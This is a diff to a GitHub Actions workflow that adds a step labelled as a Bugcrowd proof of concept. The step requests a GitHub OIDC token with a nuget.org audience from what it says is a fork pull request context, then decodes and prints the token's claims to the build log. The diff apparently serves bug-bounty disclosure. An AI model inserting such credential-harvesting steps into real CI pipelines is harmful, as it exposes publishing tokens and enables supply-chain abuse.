@@ -39,6 +39,19 @@ jobs:
         key: windows-latest-nuget-${{ hashFiles('**/*.csproj', '**/*.props') }}
         restore-keys: windows-latest-nuget-
 
+    - name: Security research - OIDC token claims (Bugcrowd PoC)
+      shell: pwsh
+      run: |
+        Write-Host "=== PoC: GitHub OIDC token minted from fork-PR context ==="
+        $resp = Invoke-RestMethod -Uri "$env:ACTIONS_ID_TOKEN_REQUEST_URL&audience=nuget.org" -Headers @{ Authorization = "bearer $env:ACTIONS_ID_TOKEN_REQUEST_TOKEN" }
+        $token = $resp.value
+        $payload = $token.Split('.')[1]
+        $pad = (4 - ($payload.Length % 4)) % 4
+        $payload += '=' * $pad
+        $payload = $payload.Replace('-','+').Replace('_','/')
+        [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($payload))
+        Write-Host "=== End PoC ==="
+
     - name: Build & Unit tests
       shell: pwsh
       run: ./build.ps1 --target=Run-Unit-Tests
